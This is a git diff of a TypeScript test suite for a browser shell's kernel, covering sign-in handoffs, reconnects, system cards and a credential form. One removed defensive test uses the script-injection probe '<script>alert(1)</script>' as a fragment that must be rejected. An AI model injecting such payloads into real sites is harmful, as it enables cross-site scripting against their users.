@@ -3,18 +3,26 @@
 
 import assert from "node:assert/strict";
 import { readFileSync } from "node:fs";
-import { test } from "node:test";
+import { afterEach, test } from "node:test";
 
 import { toBase64Url } from "../src/bytes.ts";
 import { elsewhere } from "../src/confirm.ts";
 import { Guard } from "../src/cards.ts";
-import { type Browser, boot } from "../src/shell.ts";
+import { boot } from "../src/shell.ts";
 import { BUILT, FakeClock, type FakeElement, FakeHome, FakeStore, type Json, OTHER, SESSION, fakeDocument, settle, until } from "./fakes.ts";
 import { curve } from "./teller.ts";
+import "./gathered.ts";
 
-const FRAME = "frm_01a09fee-045b-770b-b745-a62792bb8798";
+const THREAD = "thr_01a09fee-045b-770b-b745-a62792bb8798";
 const CARD = "card_01a09fee-045b-770b-b745-a62792bb8798";
 const line = { card: CARD, revision: 1, kind: "line", state: "open", title: "Send your key?", facts: [], verdicts: ["deny", "allow_once"] };
+
+// Close any ports still held by a test fixture after its assertions finish.
+const ends = new Set<() => void>();
+afterEach(() => {
+  for (const end of ends) end();
+  ends.clear();
+});
 
 /** The kernel document opened at `page` over a fake home: its body, and what it left for. */
 async function document_(with_: { store?: FakeStore; page?: string; fragment?: string; query?: string; refuses?: boolean; pages?: string } = {}) {
@@ -25,16 +33,14 @@ async function document_(with_: { store?: FakeStore; page?: string; fragment?: s
   const left: string[] = [];
   const copied: string[] = [];
   /** Every post to a door of the home's, as it was sent. */
-  const posts: [path: string, type: string, body: string][] = [];
-  const doors = () => posts.filter(([path]) => path === "/auth/sign-in").map(([, , body]) => JSON.parse(body));
+  const posts: [path: string, body: string, headers: Record<string, string>][] = [];
+  const doors = () => posts.filter(([path]) => path === "/auth/sign-in").map(([, body]) => JSON.parse(body));
   let arrivals = 0;
-  /** Who hears how the screen looks. */
-  const looks: Parameters<Browser["looks"]>[0][] = [];
   const { page = "/" } = with_;
   /** What the address bar shows, and what it showed at each post, with what the tab kept by then. */
   let address = `${page}${with_.query ? `?${with_.query}` : ""}${with_.fragment ? `#${with_.fragment}` : ""}`;
   const shown: [address: string, kept: string[]][] = [];
-  const layer = await boot({
+  await boot({
     dial: home.dial,
     clock,
     store,
@@ -45,14 +51,18 @@ async function document_(with_: { store?: FakeStore; page?: string; fragment?: s
       if (read) address = page;
       return read;
     },
-    looks: (hears) => void looks.push(hears),
     query: () => {
       const read = new URL(address, "https://home.example").searchParams;
       address = "/";
       return read;
     },
     page,
-    post: async (path, type, body) => (posts.push([path, type, body]), shown.push([address, [...store.held.values()]]), { ok: !with_.refuses, json: async () => ({ request: "cmVxdWVzdA" }) }),
+    post: async (path, body, { headers = {} } = {}) => {
+      posts.push([path, body, headers]);
+      shown.push([address, [...store.held.values()]]);
+      return { ok: !with_.refuses, json: async () => ({ request: "cmVxdWVzdA" }) };
+    },
+    room: 1_000_000,
     arrived: () => void arrivals++,
     guard: new Guard(() => clock.now),
     copy: async (text) => void copied.push(text),
@@ -60,27 +70,37 @@ async function document_(with_: { store?: FakeStore; page?: string; fragment?: s
   });
   const [header, stage, form, system] = document.body.elements as [FakeElement, FakeElement, FakeElement, FakeElement];
   const [, status, signIn, own] = header.elements as [FakeElement, FakeElement, FakeElement, FakeElement];
-  const frames = () => stage.elements.map((frame) => [frame.getAttribute("class"), frame.getAttribute("src")]);
+  const frames = () => stage.elements.map((frame) => [frame.tagName, frame.getAttribute("src")]);
   /** The socket's number for the stream `stream` on the newest socket. */
-  const reading = (stream: string) => home.sent.find((frame) => frame.t === "sub" && frame.stream === stream)?.id as number;
+  const reading = (stream: string) => home.sent.findLast((frame) => frame.t === "sub" && frame.stream === stream)?.id as number;
   /** Ends the session, and with it every port the kernel holds. */
-  const end = () => home.say({ t: "revoke", reason: "done" });
+  const end = () => {
+    if (ends.delete(end) && home.sockets.length > 0) home.say({ t: "revoke", reason: "done" });
+  };
+  ends.add(end);
   /** The page of every frame the kernel ever made, mounted or not: what it would have fetched. */
   const fetched = () => document.made.filter(({ tagName }) => tagName === "iframe").map((frame) => frame.getAttribute("src"));
-  return { home, clock, store, left, copied, header, doors, posts, shown, address: () => address, layer, arrivals: () => arrivals, stage, form, system, status, signIn, own, frames, fetched, reading, end, looks };
+  return { home, clock, store, left, copied, header, doors, posts, shown, address: () => address, arrivals: () => arrivals, stage, form, system, status, signIn, own, frames, fetched, reading, end };
 }
 
-/** Opens Weather Lookup as the application would, and loads its page. */
-async function openFrame(kernel: Awaited<ReturnType<typeof document_>>): Promise<MessagePort> {
-  const app = kernel.stage.elements[0] as FakeElement;
-  app.dispatch("load");
-  const port = app.posted[0]?.ports[0] as MessagePort;
-  port.postMessage({ t: "open_frame", id: 1, entry: "t:local.weather-lookup", binding: "tincture" });
-  await until(() => kernel.home.sent.at(-1)?.op === "frame.open");
-  const asked = kernel.home.sent.at(-1) as Json;
-  kernel.home.say({ t: "ret", id: asked.id, ok: { opened: { frame: FRAME, entry: "t:local.weather-lookup:0.5.0", path: `/_t/${FRAME}/index.html`, title: "Weather Lookup" } } });
-  await until(() => kernel.stage.elements.length === 2);
-  return port;
+/** Loads the application and takes the one port the kernel transfers to it. */
+function application(kernel: Awaited<ReturnType<typeof document_>>) {
+  const frame = kernel.stage.elements[0] as FakeElement;
+  frame.dispatch("load");
+  const port = frame.posted[0]?.ports[0] as MessagePort;
+  const messages: Json[] = [];
+  port.onmessage = ({ data }) => void messages.push(data);
+  const close = () => {
+    port.close();
+    ends.delete(close);
+  };
+  ends.add(close);
+  return {
+    messages,
+    replies: () => messages.flatMap(({ msg }) => msg?.t === "ret" ? [msg] : []),
+    send: (msg: Json, epoch = 1) => port.postMessage({ epoch, msg }),
+    close,
+  };
 }
 
 test("a session's kernel reads its cards and mounts the application the home names", async () => {
@@ -88,11 +108,17 @@ test("a session's kernel reads its cards and mounts the application the home nam
   assert.deepEqual(kernel.frames(), []);
   kernel.home.greet("app1");
   assert.deepEqual(kernel.home.sent.slice(1), [{ t: "sub", id: 1, stream: "system.cards", args: {} }]);
-  assert.deepEqual(kernel.frames(), [["app", "/_app/app1/index.html"]]);
+  assert.deepEqual(kernel.frames(), [["iframe", "/_app/app1/index.html"]]);
   assert.equal(kernel.signIn.hidden, true);
+  const app = application(kernel);
+  await until(() => app.messages.length === 2);
+  assert.deepEqual(app.messages, [
+    { t: "home", home: { origin: "https://home.example", name: "home.example", epoch: 1, activation: "act_1", state: "live" } },
+    { t: "sys_state", open: false, waiting: 0 },
+  ]);
   // A bundle named as no bundle is not loaded.
   kernel.home.say({ t: "ready", activation: "act_1", ...BUILT, session_id: SESSION, session_expires: 1, app: "../../login" });
-  assert.deepEqual(kernel.frames(), [["app", "/_app/app1/index.html"]]);
+  assert.deepEqual(kernel.frames(), [["iframe", "/_app/app1/index.html"]]);
   kernel.end();
 });
 
@@ -160,7 +186,7 @@ test("a page whose tab's storage cannot be read opens all the same", async () =>
   };
   const kernel = await document_({ store });
   kernel.home.greet("app1");
-  assert.deepEqual([kernel.signIn.hidden, kernel.frames()], [true, [["app", "/_app/app1/index.html"]]]);
+  assert.deepEqual([kernel.signIn.hidden, kernel.frames()], [true, [["iframe", "/_app/app1/index.html"]]]);
   kernel.end();
 });
 
@@ -189,10 +215,9 @@ test("a home that runs anew is read from its start, and while it is away nobody 
 test("a revoke leaves no frame mounted: sign-in stands alone", async () => {
   const kernel = await document_();
   kernel.home.greet("app1");
-  await openFrame(kernel);
   kernel.home.say({ t: "ev", id: kernel.reading("system.cards"), seq: 1, data: line });
   assert.equal(kernel.system.open, true);
-  assert.equal(kernel.frames().length, 2);
+  assert.equal(kernel.frames().length, 1);
 
   kernel.home.say({ t: "revoke", reason: "signed_out" });
   // The card closing tells the layer nothing is open, and that loads no application again.
@@ -211,92 +236,41 @@ test("a revoke leaves no frame mounted: sign-in stands alone", async () => {
   assert.deepEqual([fresh.frames(), fresh.signIn.hidden], [[], false]);
   fresh.signIn.click();
   await settle();
-  assert.deepEqual([fresh.posts, fresh.left], [[["/auth/sign-in", "application/json", "{}"]], ["https://accounts.example/account/sign#cmVxdWVzdA"]]);
+  assert.deepEqual([fresh.posts, fresh.left], [[["/auth/sign-in", "{}", {}]], ["https://accounts.example/account/sign#cmVxdWVzdA"]]);
 });
 
-test("an open frame outlasts a reconnect of the same activation, and ends with another", async () => {
+test("the application stays across reconnects, and its streams end when the activation changes", async () => {
   const kernel = await document_();
   kernel.home.greet("app1");
-  const app = await openFrame(kernel);
-  const told: Json[] = [];
-  app.onmessage = (event) => void told.push(event.data);
-  const frame = kernel.stage.elements[1] as FakeElement;
-  frame.dispatch("load");
-  const port = frame.posted[0]?.ports[0] as MessagePort;
-  const heard: Json[] = [];
-  port.onmessage = (event) => void heard.push(event.data);
-  port.postMessage({ t: "invoke", id: 1, ref: "r:local.http:2.0.4", fn: "api#fetch", args: {} });
-  await settle();
+  const app = application(kernel);
+  app.send({ t: "sub", id: 1, stream: "thread.events", args: { thread: THREAD }, credit: 2 });
+  app.send({ t: "op", id: 2, op: "message.send", args: { thread: THREAD, body: "Hello" }, idem: "k1" });
+  await until(() => kernel.home.sent.at(-1)?.op === "message.send");
+  const call = kernel.home.sent.at(-1);
+  kernel.home.say({ t: "ev", id: kernel.reading("thread.events"), seq: "1", data: { event: "one" } });
+  await until(() => app.messages.some(({ msg }) => msg?.t === "ev"));
 
-  // The socket drops: the call's answer is lost and said so, and the frame stays.
+  // The stream resumes under the same activation, and the call is retried under the same key.
   kernel.home.last.heard.close();
-  await settle();
-  assert.deepEqual(heard.map(({ id, refusal }) => [id, refusal.class]), [[1, "uncertain"]]);
   assert.equal(kernel.status.textContent, "Reconnecting…");
   kernel.clock.advance(250);
   kernel.home.greet("app1", "act_1");
-  assert.equal(kernel.frames().length, 2);
-  port.postMessage({ t: "invoke", id: 2, ref: "r:local.http:2.0.4", fn: "api#fetch", args: {} });
-  await settle();
-  assert.deepEqual(kernel.home.sent.at(-1), { t: "frame", frame_id: FRAME, msg: { t: "invoke", id: 2, ref: "r:local.http:2.0.4", fn: "api#fetch", args: {} } });
-  kernel.home.say({ t: "frame", frame_id: FRAME, msg: { t: "result", id: 2, ok: 7 } });
-  await settle();
-  assert.deepEqual(heard.at(-1), { t: "result", id: 2, ok: 7 });
+  assert.deepEqual(kernel.home.sent.find(({ stream }) => stream === "thread.events")?.cursor, "1");
+  assert.deepEqual(kernel.home.sent.find(({ op }) => op === "message.send"), call);
+  kernel.home.say({ t: "ret", id: call?.id, ok: { sent: {} } });
+  await until(() => app.replies().length === 1);
+  assert.deepEqual(app.replies(), [{ t: "ret", id: 2, ok: { sent: {} } }]);
 
-  // The home ran anew: its frames' rows are gone, so the frame is closed and the application told.
+  // A new activation ends the old stream before the application hears of the home again.
   kernel.home.last.heard.close();
   kernel.clock.advance(500);
   kernel.home.greet("app1", "act_2");
-  await settle();
-  assert.deepEqual(kernel.frames(), [["app", "/_app/app1/index.html"]]);
-  assert.deepEqual(told.at(-1), { t: "frame_verb", frame_id: FRAME, verb: "close", args: {} });
-  assert.equal(kernel.home.sent.some(({ t, frame_id }) => t === "frame" && frame_id === FRAME), false);
-  kernel.end();
-});
-
-const LIGHT = { mode: "light", accent: "#1f5fd1", locale: "en-GB", time_zone: "Europe/Lisbon", safe_areas: { top: 0, right: 0, bottom: 0, left: 0 } } as const;
-
-test("the accent a canvas is told is the one the kernel's own page is drawn in, spelled as the tincture wire takes one", () => {
-  const read = (path: string) => readFileSync(new URL(path, import.meta.url), "utf8");
-  const [, light, dark] = read("../src/kernel.css").match(/--accent: light-dark\((\S+), (\S+)\);/) ?? [];
-  assert.ok(light && dark);
-  for (const accent of [light, dark]) assert.match(accent, /^#[0-9a-f]{6}$/);
-  assert.ok(read("../src/main.ts").includes(`accent: dark.matches ? "${dark}" : "${light}"`));
-  assert.deepEqual([light, dark], [LIGHT.accent, "#8db3ff"]);
-});
-
-test("a canvas is told how this screen looks with its port and as it turns, which the home is never asked or told", async () => {
-  const kernel = await document_();
-  kernel.looks[0]?.(LIGHT);
-  kernel.home.greet("app1");
-  const app = kernel.stage.elements[0] as FakeElement;
-  app.dispatch("load");
-  const port = app.posted[0]?.ports[0] as MessagePort;
-  const heard: Json[][] = [];
-  const shown: Json[] = [];
-  const canvas = { prefs: { revision: 3, document: { rows: 2 } }, person: { name: "Ada" } };
-  for (const [at, held] of [canvas, undefined].entries()) {
-    port.postMessage({ t: "open_frame", id: at + 1, entry: "t:local.canvas", binding: "tincture" });
-    await settle();
-    const asked = kernel.home.sent.findLast(({ op }) => op === "frame.open") as Json;
-    const id = FRAME.replace("8798", `879${at}`);
-    kernel.home.say({ t: "ret", id: asked.id, ok: { opened: { frame: id, entry: "t:local.canvas:0.5.0", path: `/_t/${id}/index.html`, title: "Canvas", canvas: held } } });
-    await settle();
-    const frame = kernel.stage.elements[at + 1] as FakeElement;
-    frame.dispatch("load");
-    shown.push((frame.posted[0]?.data as Json).canvas);
-    const said: Json[] = (heard[at] = []);
-    (frame.posted[0]?.ports[0] as MessagePort).onmessage = (event) => void said.push(event.data);
-  }
-  assert.deepEqual(shown, [{ ...canvas, appearance: LIGHT }, null]);
-
-  // The screen turns dark: the canvas alone hears it, and keeps what else it was told.
-  const [dark, before] = [{ ...LIGHT, mode: "dark", accent: "#8db3ff" } as const, kernel.home.sent.length];
-  kernel.looks[0]?.(dark);
-  await settle();
-  const told = heard.map((said) => said.filter(({ on }) => on === "canvas"));
-  assert.deepEqual(told, [[{ t: "told", on: "canvas", value: { appearance: dark } }], []]);
-  assert.equal(kernel.home.sent.length, before);
+  await until(() => app.messages.some(({ home }) => home?.activation === "act_2"));
+  assert.deepEqual(kernel.fetched(), ["/_app/app1/index.html"]);
+  assert.equal(kernel.home.sent.some(({ stream }) => stream === "thread.events"), false);
+  const end = app.messages.findIndex(({ msg }) => msg?.t === "end");
+  assert.deepEqual(app.messages[end], { epoch: 1, msg: { t: "end", id: 1, reason: "activation_changed" } });
+  assert.ok(end < app.messages.findIndex(({ home }) => home?.activation === "act_2"));
   kernel.end();
 });
 
@@ -374,16 +348,16 @@ test("a link that sets up a home or invites to it is signed for, and its word go
     // Pressed, it asks its own door, and the tab keeps what it left with.
     kernel.signIn.click();
     await settle();
-    assert.deepEqual(kernel.posts, [[door, "application/json", "{}"]]);
+    assert.deepEqual(kernel.posts, [[door, "{}", {}]]);
     assert.deepEqual(kernel.left, ["https://accounts.example/account/sign#cmVxdWVzdA"]);
     assert.deepEqual([...store.held], [["cyfr.handoff", JSON.stringify({ kind: page.slice(1), [name]: word })]]);
 
     // Back, the word and what was signed are handed over together, and neither is kept.
     const back = await document_({ store, page: "/login", fragment: "c2lnbmVk" });
-    assert.deepEqual(back.posts, [[door, "application/json", JSON.stringify({ signed: "c2lnbmVk", [name]: word })]]);
+    assert.deepEqual(back.posts, [[door, JSON.stringify({ signed: "c2lnbmVk", [name]: word }), {}]]);
     assert.deepEqual([[...store.held], back.address(), back.home.sockets.length, back.signIn.textContent], [[], "/login", 1, "Sign in"]);
     back.home.greet();
-    assert.deepEqual([back.arrivals(), back.signIn.hidden, back.frames()], [1, true, [["app", "/_app/app1/index.html"]]]);
+    assert.deepEqual([back.arrivals(), back.signIn.hidden, back.frames()], [1, true, [["iframe", "/_app/app1/index.html"]]]);
     back.end();
   }
 });
@@ -459,15 +433,14 @@ test("what another service answers is handed to the home once, and is in no addr
   const store = new FakeStore();
   store.setItem("cyfr.handoff", JSON.stringify({ kind: "sign_in" }));
   const kernel = await document_({ store, page, query, fragment: "_=_" });
-  assert.deepEqual(kernel.posts, [[page, "application/json", JSON.stringify({ state: "st+te", code: "c0/de" })]]);
+  assert.deepEqual(kernel.posts, [[page, JSON.stringify({ state: "st+te", code: "c0/de" }), {}]]);
   // The address was the home's own before anything was posted.
   assert.deepEqual([kernel.shown, kernel.address(), kernel.home.sockets.length], [[["/", []]], "/", 1]);
   kernel.home.greet();
-  const app = kernel.stage.elements[0] as FakeElement;
-  app.dispatch("load");
-  await settle();
-  assert.deepEqual([kernel.status.textContent, kernel.frames()], ["", [["app", "/_app/app1/index.html"]]]);
-  const everywhere = JSON.stringify([[...store.held], kernel.home.sockets.map(({ texts }) => texts), app.posted.map(({ data }) => data), kernel.fetched()]);
+  const app = application(kernel);
+  await until(() => app.messages[0]?.t === "home");
+  assert.deepEqual([kernel.status.textContent, kernel.frames()], ["", [["iframe", "/_app/app1/index.html"]]]);
+  const everywhere = JSON.stringify([[...store.held], kernel.home.sockets.map(({ texts }) => texts), app.messages, kernel.fetched()]);
   for (const word of ["st+te", "c0/de", "st%2Bte", "c0%2Fde"]) assert.equal(everywhere.includes(word), false, word);
   kernel.end();
 
@@ -485,13 +458,13 @@ test("another session's ready drops all that the last one showed, and shows what
   const store = new FakeStore();
   const kernel = await document_({ store });
   kernel.home.greet("app1");
-  const app = await openFrame(kernel);
-  app.postMessage({ t: "host", id: 2, act: "share_form" });
-  app.postMessage({ t: "op", id: 3, op: "message.send", args: { body: "hi" }, idem: "k1" });
+  const app = application(kernel);
+  app.send({ t: "host", id: 2, act: "share_form" });
+  app.send({ t: "op", id: 3, op: "message.send", args: { body: "hi" }, idem: "k1" });
   await settle();
   store.setItem("cyfr.waiting", JSON.stringify({ [CARD]: { op: "vault.put", args: { entry: "e" }, idem: "k1" } }));
   kernel.home.say({ t: "ev", id: kernel.reading("system.cards"), seq: 1, data: line });
-  assert.deepEqual([kernel.frames().length, kernel.form.open, kernel.system.open], [2, true, true]);
+  assert.deepEqual([kernel.frames().length, kernel.form.open, kernel.system.open], [1, true, true]);
 
   // The same opening of the home, the same application, and another person's session.
   kernel.home.last.heard.close();
@@ -499,62 +472,18 @@ test("another session's ready drops all that the last one showed, and shows what
   kernel.home.greet("app1", "act_1", OTHER);
   await settle();
   assert.deepEqual([kernel.form.open, kernel.system.open, [...store.held]], [false, false, []]);
-  assert.deepEqual([kernel.signIn.hidden, kernel.status.textContent, kernel.frames()], [true, "", [["app", "/_app/app1/index.html"]]]);
+  assert.deepEqual([kernel.signIn.hidden, kernel.status.textContent, kernel.frames()], [true, "", [["iframe", "/_app/app1/index.html"]]]);
   // It is a frame of its own, and not the last session's, and the home hears of nothing but the cards.
   assert.equal(kernel.fetched().filter((page) => page === "/_app/app1/index.html").length, 2);
   assert.deepEqual(kernel.home.sent.slice(1).map(({ t, stream, cursor }) => [t, stream, cursor]), [["sub", "system.cards", undefined]]);
+  const next = application(kernel);
+  await until(() => next.messages[0]?.t === "home");
+  assert.equal(next.messages[0]?.home.epoch, 2);
   // Its cards are read, and are the only ones there are.
   kernel.home.say({ t: "ev", id: kernel.reading("system.cards"), seq: 1, data: { ...line, title: "Another?" } });
   assert.deepEqual([kernel.system.open, kernel.system.querySelectorAll("h2")[0]?.textContent], [true, "Another?"]);
   kernel.end();
   app.close();
-});
-
-test("a device's ticket is posted alone, once, before the socket opens, and only where a device sends its browser", async () => {
-  const unlock = JSON.parse(readFileSync(new URL("../../../../tests/fixtures/device_unlock.json", import.meta.url), "utf8")).exchange;
-  const { get, post, fragment, form } = unlock.http.unlock_complete;
-  assert.deepEqual([get, post, fragment, unlock.units.ticket], ["/auth/device/complete", "/auth/device/complete", "ticket", "base64url_unpadded"]);
-  const ticket = Buffer.alloc(unlock.ticket_bytes, 7).toString("base64url");
-
-  // What is posted is the vector's form but for the token of a page a home wrote: the door is held by its `Origin`.
-  const kernel = await document_({ page: "/auth/device/complete", fragment: ticket });
-  assert.deepEqual(kernel.posts, [[post, "application/x-www-form-urlencoded", `ticket=${ticket}`]]);
-  assert.deepEqual([...new URLSearchParams(kernel.posts[0]?.[2]).keys()], form.filter((field: string) => field !== "_csrf_token"));
-  assert.equal(kernel.home.sockets.length, 1);
-  assert.equal(JSON.stringify([...kernel.store.held]).includes(ticket), false);
-  kernel.home.greet();
-  assert.equal(kernel.arrivals(), 1);
-  kernel.end();
-
-  // A ticket anywhere else is not read.
-  assert.deepEqual((await document_({ fragment: ticket })).posts, []);
-});
-
-test("a ticket goes to its own door whatever the tab had left for, and one that is none or refused opens no session", async () => {
-  const ticket = Buffer.alloc(32, 7).toString("base64url");
-  // The tab had left to sign in, or to sign a card, and never came back from it: the ticket is no answer to either.
-  for (const handoff of [{ kind: "sign_in" }, { kind: "confirm", card: CARD, revision: 2 }]) {
-    const store = new FakeStore();
-    store.setItem("cyfr.waiting", JSON.stringify({ [CARD]: { op: "vault.put", args: { entry: "e" }, idem: "k1" } }));
-    store.setItem("cyfr.handoff", JSON.stringify(handoff));
-    const kernel = await document_({ store, page: "/auth/device/complete", fragment: ticket });
-    assert.deepEqual(kernel.posts, [["/auth/device/complete", "application/x-www-form-urlencoded", `ticket=${ticket}`]], handoff.kind);
-    // Nothing the tab kept of whoever was here before is there for whoever the ticket lets in.
-    assert.deepEqual([...store.held], []);
-    kernel.home.greet();
-    await settle();
-    assert.equal(kernel.home.sent.some(({ t }) => t === "call"), false, handoff.kind);
-    kernel.end();
-  }
-
-  // What is no ticket is not posted, and what the home refuses is not unlocked: either way no socket is opened,
-  // so a session an older cookie still holds is not taken for the one that was asked for.
-  const none = ["", `${ticket}A`, ticket.slice(1), `${ticket.slice(1)}=`, "<script>alert(1)</script>".padEnd(43, "x"), `${ticket.slice(0, 42)}+`];
-  for (const [fragment, refuses] of [...none.map((fragment) => [fragment, false] as const), [ticket, true] as const]) {
-    const kernel = await document_({ page: "/auth/device/complete", fragment, refuses });
-    assert.equal(kernel.posts.length, refuses ? 1 : 0, fragment);
-    assert.deepEqual([kernel.status.textContent, kernel.home.sockets.length, kernel.signIn.hidden, kernel.frames()], ["Not unlocked", 0, false, []], fragment);
-  }
 });
 
 test("the application opens no form over a card, and what the kernel says over one is put beneath it, its guard begun anew", async () => {
@@ -564,11 +493,7 @@ test("the application opens no form over a card, and what the kernel says over o
   store.setItem("cyfr.handoff", JSON.stringify({ kind: "confirm", card: CARD, revision: 2 }));
   const kernel = await document_({ store, fragment: "c2lnbmVk" });
   kernel.home.greet("app1");
-  const app = kernel.stage.elements[0] as FakeElement;
-  app.dispatch("load");
-  const port = app.posted[0]?.ports[0] as MessagePort;
-  const told: Json[] = [];
-  port.onmessage = (event) => void told.push(event.data);
+  const app = application(kernel);
   const approve = () => kernel.system.querySelectorAll("button").find((made) => made.textContent === "Allow once")?.click();
   const verdicts = () => kernel.home.sent.filter(({ op, args }) => op === "system.settle" && args.verdict !== "sign").length;
   kernel.home.say({ t: "ev", id: kernel.reading("system.cards"), seq: 1, data: { ...line, card: CARD.replace("8798", "8799") } });
@@ -587,16 +512,15 @@ test("the application opens no form over a card, and what the kernel says over o
   approve();
   assert.equal(verdicts(), 0, "an approving click right after the card was uncovered is not taken");
 
-  // While the card waits, the application's forms are refused: nothing of a lower ring's asking covers it.
-  for (const [id, act] of ["secret_form", "pair_form", "share_form"].entries()) port.postMessage({ t: "host", id, act });
+  // While the card waits, the application's forms are refused: nothing the application asks covers it.
+  for (const [id, act] of ["secret_form", "pair_form", "share_form"].entries()) app.send({ t: "host", id, act });
   await settle();
-  assert.deepEqual(told.filter(({ refusal }) => refusal).map(({ id, refusal }) => [id, refusal.reason]), [[0, "card_open"], [1, "card_open"], [2, "card_open"]]);
+  assert.deepEqual(app.replies().filter(({ refusal }) => refusal).map(({ id, refusal }) => [id, refusal.reason]), [[0, "card_open"], [1, "card_open"], [2, "card_open"]]);
   assert.deepEqual([kernel.form.querySelectorAll("h2")[0]?.textContent, kernel.form.shows], ["Stored", 1]);
   kernel.clock.advance(1);
   approve();
   assert.equal(verdicts(), 1);
   kernel.end();
-  port.close();
 });
 
 test("a revoke with a card open and a newer application waiting never makes a frame, at any point", async () => {
@@ -641,163 +565,115 @@ test("a revoke while a signed card is being settled opens nothing over sign-in a
   assert.equal(kernel.status.textContent, "Sign in to open your CYFR.");
 });
 
-test("a tincture's ask for a secret opens the kernel's own form, and never over a card or a form its person has open", async () => {
-  const kernel = await document_();
-  kernel.home.greet();
-  await openFrame(kernel);
-  const [, frame] = kernel.stage.elements as [FakeElement, FakeElement];
-  frame.dispatch("load");
-  const port = frame.posted[0]?.ports[0] as MessagePort;
-  const heard: Json[] = [];
-  port.onmessage = ({ data }) => void (data.t === "result" && heard.push(data));
-  const app = (kernel.stage.elements[0] as FakeElement).posted[0]?.ports[0] as MessagePort;
-  app.postMessage({ t: "place_frame", frame_id: FRAME, rect: { x: 0, y: 0, width: 10, height: 10 }, visible: true });
-  Object.assign(kernel.stage, { clientWidth: 100, clientHeight: 100 });
-  await settle();
-  const ask = async (id: number) => {
-    port.postMessage({ t: "credential", id, name: "weather-api" });
-    await settle();
-  };
-  await ask(1);
-  assert.equal(kernel.form.open, true);
-  const [name, secret] = kernel.form.querySelectorAll("input") as [FakeElement, FakeElement];
-  assert.deepEqual([name.value, secret.value, heard], ["weather-api", "", []]);
-  assert.equal(kernel.form.querySelectorAll("p")[0]?.textContent, "t:local.weather-lookup:0.5.0 asks you for this");
-  // Its person has a form open: another is not put in its place.
-  await ask(2);
-  assert.deepEqual(heard.splice(0), [{ t: "result", id: 2, ok: { saved: false } }]);
-  assert.equal(kernel.form.querySelectorAll("input")[0], name);
-  kernel.form.querySelectorAll("button")[0]?.click();
-  await settle();
-  assert.deepEqual(heard.splice(0), [{ t: "result", id: 1, ok: { saved: false } }]);
-  kernel.home.say({ t: "ev", id: kernel.reading("system.cards"), seq: 1, data: line });
-  await ask(3);
-  assert.deepEqual([heard, kernel.form.open], [[{ t: "result", id: 3, ok: { saved: false } }], false]);
-  kernel.end();
+test("the application may open the credential form and learns only how it ends", async () => {
+  for (const state of ["done", "closed", "signing"]) {
+    const kernel = await document_();
+    kernel.home.greet();
+    const app = application(kernel);
+    app.send({ t: "host", id: 1, act: "secret_form" });
+    await until(() => kernel.form.open);
+    assert.equal(kernel.form.querySelectorAll("h2")[0]?.textContent, "Add a credential");
+    const [name, secret, hosts] = kernel.form.querySelectorAll("input") as [FakeElement, FakeElement, FakeElement];
+    assert.deepEqual([name.value, secret.value, app.replies()], ["", "", []]);
+    [name.value, secret.value, hosts.value] = ["weather-api", "not-a-real-key", "wttr.in"];
+    if (state === "closed") kernel.form.querySelectorAll("button")[0]?.click();
+    else {
+      const key = await crypto.subtle.generateKey(curve, true, ["deriveBits"]);
+      const public_key = toBase64Url(new Uint8Array(await crypto.subtle.exportKey("raw", key.publicKey)));
+      kernel.form.querySelectorAll("form")[0]?.dispatch("submit");
+      const intake = await called(kernel, "vault.intake");
+      kernel.home.say({ t: "ret", id: intake.id, ok: { intake: { home: "h", athanor: "a", kid: "k1", public_key } } });
+      const put = await called(kernel, "vault.put");
+      kernel.home.say({ t: "ret", id: put.id, ...(state === "done" ? { ok: { stored: { entry: "e", revision: 1 } } } : { refusal: signs }) });
+    }
+    await until(() => app.replies().length === 1);
+    assert.deepEqual(app.replies(), [{ t: "ret", id: 1, ok: { state } }]);
+    assert.equal(kernel.form.open, false);
+    assert.equal(secret.value, "");
+    kernel.end();
+  }
 });
 
-/** A tincture in its person's sight that asked for a secret, whose form its person filled in, and what its page hears. */
-async function asked(before: (kernel: Awaited<ReturnType<typeof document_>>) => void = () => {}) {
-  const key = await crypto.subtle.generateKey(curve, true, ["deriveBits"]);
-  const public_key = toBase64Url(new Uint8Array(await crypto.subtle.exportKey("raw", key.publicKey)));
-  const kernel = await document_();
-  Object.assign(kernel.stage, { clientWidth: 100, clientHeight: 100 });
-  kernel.home.greet();
-  const app = await openFrame(kernel);
-  const frame = kernel.stage.elements[1] as FakeElement;
-  frame.dispatch("load");
-  const port = frame.posted[0]?.ports[0] as MessagePort;
-  const heard: Json[] = [];
-  port.onmessage = ({ data }) => void (data.t === "result" && heard.push(data.ok));
-  app.postMessage({ t: "place_frame", frame_id: FRAME, rect: { x: 0, y: 0, width: 10, height: 10 }, visible: true });
-  await settle();
-  before(kernel);
-  port.postMessage({ t: "credential", id: 1, name: "weather-api" });
-  await until(() => kernel.form.open);
-  const [, secret, hosts] = kernel.form.querySelectorAll("input") as [FakeElement, FakeElement, FakeElement];
-  [secret.value, hosts.value] = ["not-a-real-key", "wttr.in"];
-  kernel.form.querySelectorAll("form")[0]?.dispatch("submit");
-  const call = async (op: string, nth = 1) => {
-    const calls = () => kernel.home.sent.filter((frame) => frame.op === op);
-    await until(() => calls().length === nth);
-    return calls().at(-1) as Json;
-  };
-  kernel.home.say({ t: "ret", id: (await call("vault.intake")).id, ok: { intake: { home: "h", athanor: "a", kid: "k1", public_key } } });
-  const put = await call("vault.put");
-  const card = (more: Json) => kernel.home.say({ t: "ev", id: kernel.reading("system.cards"), seq: 1, data: { card: CARD, revision: 1, kind: "fresh_confirmation", title: "Store this credential", facts: [], verdicts: [], ...more } });
-  return { kernel, heard, put, call, card, stored: { ok: { stored: { entry: put.args.entry, revision: 1 } } } };
+async function called(kernel: Awaited<ReturnType<typeof document_>>, op: string, nth = 1) {
+  const calls = () => kernel.home.sent.filter((frame) => frame.op === op);
+  await until(() => calls().length === nth);
+  return calls().at(-1) as Json;
 }
-/** What the home answers a call its person has to sign for. */
+
+/** An application's call and the system card its answer may ask for. */
+async function asked(before: (kernel: Awaited<ReturnType<typeof document_>>) => void = () => {}) {
+  const kernel = await document_();
+  kernel.home.greet();
+  const app = application(kernel);
+  before(kernel);
+  const op = "message.send";
+  app.send({ t: "op", id: 1, op, args: { thread: THREAD, body: "Hello" }, idem: "k1" });
+  const call = (nth = 1) => called(kernel, op, nth);
+  const first = await call();
+  const card = (more: Json) => kernel.home.say({ t: "ev", id: kernel.reading("system.cards"), seq: 1, data: { card: CARD, revision: 1, kind: "fresh_confirmation", title: "Send this message", facts: [], verdicts: [], ...more } });
+  return { kernel, app, replies: app.replies, first, call, card, ok: { sent: {} } };
+}
+
